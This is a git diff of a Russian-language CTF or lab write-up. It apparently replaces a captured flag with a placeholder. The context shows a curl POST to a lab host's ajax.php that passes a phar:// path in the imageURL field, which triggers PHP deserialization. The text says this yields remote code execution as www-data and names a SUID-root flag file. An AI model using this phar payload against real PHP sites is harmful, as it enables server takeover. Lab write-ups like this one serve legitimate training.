@@ -112,7 +112,7 @@ curl -s -X POST http://10.124.1.236/ajax.php \
   --data-urlencode 'imageURL=phar:///var/www/html/images/f940c252bcd61626.txt'
 ```
 
-Ответ: `dab92aa6-f1c9-4f7e-b678-82af12aad4c0` + JSON-хвост от `__destruct` — **RCE от `www-data`**.
+Ответ: `<ФЛАГ: см. _SPRINT/.ai-out/flags-new.txt>` + JSON-хвост от `__destruct` — **RCE от `www-data`**.
 
 Флаг: `/home/rceflag` (SUID root, `-rwsr-xr-x`). Флаг — в `.ai-out/flags-new.txt` (не в git).
 
